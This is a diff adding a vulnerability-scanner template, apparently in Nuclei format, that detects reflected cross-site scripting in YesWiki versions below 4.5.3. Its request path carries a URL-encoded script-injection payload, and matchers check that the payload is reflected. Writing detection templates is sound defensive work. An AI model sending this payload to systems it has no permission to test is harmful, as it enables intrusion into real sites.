@@ -1,0 +1,35 @@
+id: yeswiki-reflected-xss
+name: YesWiki - Cross-Site Scripting
+author: MuhammadWaseem
+severity: high
+description: YesWiki versions < 4.5.3 are vulnerable to multiple reflected cross-site scripting (XSS) vulnerabilities, allowing arbitrary JavaScript execution.
+tags:
+- xss
+- yeswiki
+- cms
+- nuclei
+references:
+- https://github.com/YesWiki/yeswiki/security/advisories/GHSA-5724-x3rh-5qqq
+info:
+  remediation: 'Upgrade to YesWiki version 4.6.0 or later.
+
+    '
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /?PagePrincipale/listpages&tags=%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - yeswiki-base
+  - type: dsl
+    dsl:
+    - contains(content_type, "text/html")
+  - type: status
+    status:
+    - 200
